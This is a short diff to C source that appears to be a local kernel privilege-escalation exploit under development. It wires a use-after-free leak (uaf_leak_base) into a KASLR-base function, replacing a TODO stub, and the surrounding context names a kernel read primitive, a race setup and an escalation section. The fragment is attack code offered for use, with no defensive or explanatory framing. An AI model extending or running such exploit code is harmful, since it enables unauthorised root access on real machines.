@@ -26,6 +26,8 @@
 #define DF2_COMM "libdfroot.so"
 
 static uint64_t g_kbase;
+#include "text_offsets.h"
+uint64_t uaf_leak_base(void);
 
 /* TODO: replace both with the 98260 primitive. */
 static int kread(uint64_t kaddr, void *buf, size_t len) {
@@ -52,10 +54,10 @@ static int race_setup(void) {
     return g_primed ? 0 : -1;
 }
 
-static uint64_t kaslr_base(void) {
-    /* TODO: leak a text pointer out of the reclaimed object and mask to the
-     * 2MB-aligned base. */
-    return g_kbase;
+static uint64_t kaslr_base(void)
+{
+	if (!g_kbase) g_kbase = uaf_leak_base();
+	return g_kbase;
 }
 
 /* ---- escalation ------------------------------------------------------- */
